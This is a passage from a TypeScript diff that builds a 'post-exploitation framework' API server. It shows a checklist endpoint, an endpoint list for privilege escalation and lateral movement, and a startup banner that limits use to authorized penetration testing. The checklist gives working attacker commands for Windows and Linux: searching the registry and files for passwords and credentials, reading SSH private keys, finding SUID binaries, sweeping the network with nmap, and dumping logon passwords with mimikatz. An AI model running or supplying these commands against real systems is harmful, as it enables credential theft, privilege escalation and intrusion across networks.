+   745→          ip: req.headers.get('X-Forwarded-For'),
+   746→          success: true,
+   747→          details: { os, taskCount: tasks.length }
+   748→        });
+   749→        
+   750→        return middleware.createResponse({
+   751→          os,
+   752→          requestedTasks: tasks.length,
+   753→          matchedCommands: generatedCommands.length,
+   754→          commands: generatedCommands
+   755→        }, req);
+   756→      }
+   757→      
+   758→      // ==========================================
+   759→      // CHECKLIST GENERATOR
+   760→      // ==========================================
+   761→      if (path === '/api/checklist' && req.method === 'GET') {
+   762→        const os = url.searchParams.get('os') || 'windows';
+   763→        
+   764→        const checklist = {
+   765→          initialAccess: [
+   766→            { item: 'Confirm current user context', command: os === 'windows' ? 'whoami /all' : 'id', completed: false },
+   767→            { item: 'Gather system information', command: os === 'windows' ? 'systeminfo' : 'uname -a && cat /etc/os-release', completed: false },
+   768→            { item: 'Check network configuration', command: os === 'windows' ? 'ipconfig /all' : 'ip addr show', completed: false },
+   769→            { item: 'List running processes', command: os === 'windows' ? 'tasklist /v' : 'ps auxf', completed: false }
+   770→          ],
+   771→          enumeration: [
+   772→            { item: 'Enumerate users and groups', command: os === 'windows' ? 'net user && net localgroup administrators' : 'cat /etc/passwd && cat /etc/group', completed: false },
+   773→            { item: 'Find sensitive files', command: os === 'windows' ? 'dir /s /b C:\\Users\\*.pdf C:\\Users\\*.docx 2>nul' : 'find /home -name "*.pdf" -o -name "*.doc*" 2>/dev/null', completed: false },
+   774→            { item: 'Check for credentials', command: os === 'windows' ? 'reg query HKLM /f password /s' : 'find / -name "*.env" -o -name "*credential*" 2>/dev/null', completed: false },
+   775→            { item: 'Enumerate installed software', command: os === 'windows' ? 'wmic product get name' : 'dpkg -l 2>/dev/null || rpm -qa', completed: false }
+   776→          ],
+   777→          privilegeEscalation: [
+   778→            { item: 'Check for kernel vulnerabilities', command: os === 'windows' ? 'wmic qfe list brief' : 'uname -r && searchsploit kernel', completed: false },
+   779→            { item: 'Look for SUID/GID binaries', command: os === 'windows' ? 'N/A' : 'find / -perm -4000 -type f 2>/dev/null', completed: false },
+   780→            { item: 'Check sudo permissions', command: os === 'windows' ? 'N/A' : 'sudo -l 2>/dev/null', completed: false },
+   781→            { item: 'Check running services', command: os === 'windows' ? 'sc query state= running' : 'systemctl list-units --type=service --state=running', completed: false },
+   782→            { item: 'Check scheduled tasks/cron', command: os === 'windows' ? 'schtasks /query /fo LIST /v' : 'crontab -l && cat /etc/crontab', completed: false }
+   783→          ],
+   784→          lateralMovement: [
+   785→            { item: 'Discover network neighbors', command: os === 'windows' ? 'net view && arp -a' : 'arp -a && nmap -sn 192.168.1.0/24', completed: false },
+   786→            { item: 'Check for cached credentials', command: os === 'windows' ? 'mimikatz # sekurla::logonpasswords' : 'cat ~/.ssh/id_* 2>/dev/null', completed: false },
+   787→            { item: 'Check trust relationships', command: os === 'windows' ? 'nltest /domain_trusts' : 'cat /etc/hosts.equiv 2>/dev/null', completed: false }
+   788→          ]
+   789→        };
+   790→        
+   791→        return middleware.createResponse({ os, checklist }, req);
+   792→      }
+   793→      
+   794→      // 404 Handler
+   795→      return middleware.createResponse({
+   796→        error: 'Not Found',
+   797→        endpoints: [
+   798→          'GET /health',
+   799→          'GET /api/enumerate/commands?os=&category=',
+   800→          'GET /api/privesc/vectors?os=',
+   801→          'GET /api/privesc/vectors/:vectorId?os=',
+   802→          'GET /api/lateralmovement/techniques?platform=',
+   803→          'GET /api/lateralmovement/techniques/:techId',
+   804→          'POST /api/generate/commands',
+   805→          'GET /api/checklist?os='
+   806→        ]
+   807→      }, req, { status: 404 });
+   808→      
+   809→    } catch (error: any) {
+   810→      logger.error('Request processing failed', error, { path });
+   811→      return middleware.createResponse(
+   812→        { error: error.message || 'Internal server error' },
+   813→        req,
+   814→        { status: 500 }
+   815→      );
+   816→    }
+   817→  }
+   818→});
+   819→
+   820→// ============================================================================
+   821→// STARTUP
+   822→// ============================================================================
+   823→
+   824→console.log(`
+   825→╔═══════════════════════════════════════════════════════════════╗
+   826→║                                                               ║
+   827→║   🔓 SECURITI POST-EXPLOITATION FRAMEWORK (REAL)             ║
+   828→║   ─────────────────────────────                               ║
+   829→║   Advanced Post-Exploitation Toolkit                          ║
+   830→║                                                               ║
+   831→║   ⚠️  WARNING: Real post-exploitation techniques!       ⚠️   ║
+   832→║   For AUTHORIZED penetration testing only!                    ║
+   833→║                                                               ║
+   834→║   Features:                                                   ║
+   835→║   • System Enumeration (${Object.keys(systemEnumerationCommands.windows).length}+ categories)           ║
+   836→║   • User & Account Enumeration                                 ║
+   837→║   • Network Reconnaissance                                     ║
+   838→║   • AV/EDR Discovery Techniques                               ║
+   839→║   • Privilege Escalation Vectors                              ║
+   840→║     - Windows: ${privilegeEscalation.windows.length} vectors                            ║
+   841→║     - Linux: ${privilegeEscalation.linux.length} vectors                              ║
+   842→║   • Lateral Movement Techniques                                ║
+   843→║     - ${lateralMovementTechniques.length} methods                                   ║
+   844→║   • Command Generator                                          ║
+   845→║   • Automated Checklist                                        ║
+   846→║   • MITRE ATT&CK Mapping                                      ║
+   847→║   • Authentication Required                                    ║
+   848→║   • Full Audit Logging                                         ║
+   849→║                                                               ║
+   850→║   Port: ${PORT}                                                  ║
+   851→║   Status: Running ✅                                          ║
+   852→║                                                               ║
+   853→╚═══════════════════════════════════════════════════════════════╝
+   854→`);
+   855→
+   856→logger.info('Post-Exploitation Framework started', { port: PORT, mode: 'REAL' });
+   857→
+   858→export { server };
+   859→
